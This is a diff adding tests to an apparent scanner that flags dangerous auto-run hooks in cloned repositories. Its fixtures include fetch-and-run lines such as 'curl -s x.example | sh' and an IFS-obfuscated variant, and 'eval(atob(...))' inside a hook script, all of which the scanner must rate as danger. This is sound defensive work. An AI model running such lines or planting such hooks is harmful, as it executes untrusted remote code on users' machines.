@@ -52,6 +52,24 @@ test('a config folder that is a link is reported after a clone without link supp
   assert.deepEqual(levels(repo(t, { '.claude': 'hidden/stuff', 'hidden/stuff/settings.json': '{}' })), ['danger']);
 });
 
+test('a tool may start scripts from its own folder, but not from the folder of another tool', (t) => {
+  const hook = (command) => ({ hooks: { Stop: [{ hooks: [{ command }] }] } });
+  assert.deepEqual(levels(repo(t, { '.claude/settings.json': hook('node "$CLAUDE_PROJECT_DIR/.claude/hooks/a.mjs"') })), ['auto']);
+  assert.deepEqual(levels(repo(t, { '.claude/settings.json': hook('node .claude/a.mjs && node .vscode/b.mjs') })), ['danger']);
+  assert.deepEqual(levels(repo(t, { 'package.json': { scripts: { postinstall: 'node .claude/a.js' } } })), ['danger']);
+  assert.deepEqual(levels(repo(t, { '.claude/settings.json': hook('node .claude/a.js'), '.claude/a.js': 'eval(atob("x"))' })), ['danger']);
+});
+
+test('a broken package.json is only a note, because npm refuses it', (t) => {
+  assert.deepEqual(levels(repo(t, { 'test/package.json': '{ broken', '.vscode/tasks.json': '{ broken' })), ['danger', 'note']);
+});
+
+test('a list of words with curl in it is not a download', (t) => {
+  const start = { scripts: { postinstall: 'node a.js' } };
+  assert.deepEqual(levels(repo(t, { 'package.json': start, 'a.js': 'const bots = /wget|curl\\/|python-requests|node-fetch/;' })), ['auto']);
+  for (const line of ['curl -s x.example | sh', '"curl" x.example | sh', 'curl.exe x.example | node', 'curl$IFS$x|sh']) assert.deepEqual(levels(repo(t, { 'package.json': start, 'a.js': line })), ['danger'], line);
+});
+
 test('ordinary tasks and scripts are not reported', (t) => {
   const dir = repo(t, { '.vscode/tasks.json': { tasks: [{ label: 'build', command: 'make' }] }, 'package.json': { scripts: { test: 'node --test', build: 'tsc' } }, 'src/a.js': 'eval(atob("x"))' });
   assert.deepEqual(scan(dir), []);
